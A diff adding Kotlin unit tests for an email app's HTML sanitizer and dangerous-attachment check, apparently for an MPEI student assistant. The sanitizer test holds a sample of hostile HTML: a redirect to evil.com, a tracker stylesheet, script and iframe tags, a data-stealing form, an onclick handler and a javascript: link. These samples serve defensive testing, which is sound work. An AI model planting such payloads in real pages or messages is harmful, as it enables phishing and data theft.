@@ -216,4 +216,44 @@ class EmailModelTest {
         assertTrue(pageResult.hasMore)
         assertEquals(50, pageResult.totalMessages)
     }
+
+    @Test
+    fun `test sanitizeEmailHtml strips scripts, iframes, events, javascript links and keeps tables`() {
+        val maliciousHtml = """
+            <html><head>
+                <meta http-equiv="refresh" content="0;url=https://evil.com">
+                <link rel="stylesheet" href="https://tracker.evil/leak.css">
+                <script>alert(1)</script>
+            </head><body>
+                <iframe src="https://evil.com"></iframe>
+                <form action="https://evil.com/steal"><input type="text"></form>
+                <p onclick="steal()">Привет</p>
+                <a href="javascript:alert(1)">Bad link</a>
+                <a href="https://mpei.ru">Good link</a>
+                <table><tr><td>Оценка</td><td>5</td></tr></table>
+            </body></html>
+        """.trimIndent()
+
+        val cleaned = ru.mpei.assistant.ui.email.sanitizeEmailHtml(maliciousHtml)
+        assertFalse(cleaned.contains("<script", ignoreCase = true))
+        assertFalse(cleaned.contains("<iframe", ignoreCase = true))
+        assertFalse(cleaned.contains("<form", ignoreCase = true))
+        assertFalse(cleaned.contains("onclick", ignoreCase = true))
+        assertFalse(cleaned.contains("javascript:", ignoreCase = true))
+        assertFalse(cleaned.contains("leak.css", ignoreCase = true))
+        assertFalse(cleaned.contains("refresh", ignoreCase = true))
+        assertTrue(cleaned.contains("Привет"))
+        assertTrue(cleaned.contains("https://mpei.ru"))
+        assertTrue(cleaned.contains("Оценка"))
+    }
+
+    @Test
+    fun `test isDangerousAttachment blocks executables and allows safe documents`() {
+        assertTrue(ru.mpei.assistant.ui.email.isDangerousAttachment("update.apk", "application/octet-stream"))
+        assertTrue(ru.mpei.assistant.ui.email.isDangerousAttachment("bundle.apks", "application/octet-stream"))
+        assertTrue(ru.mpei.assistant.ui.email.isDangerousAttachment("payload.exe", "application/x-msdownload"))
+        assertTrue(ru.mpei.assistant.ui.email.isDangerousAttachment("doc.bin", "application/vnd.android.package-archive"))
+        assertFalse(ru.mpei.assistant.ui.email.isDangerousAttachment("report.pdf", "application/pdf"))
+        assertFalse(ru.mpei.assistant.ui.email.isDangerousAttachment("lab1.docx", "application/vnd.openxmlformats-officedocument.wordprocessingml.document"))
+    }
 }
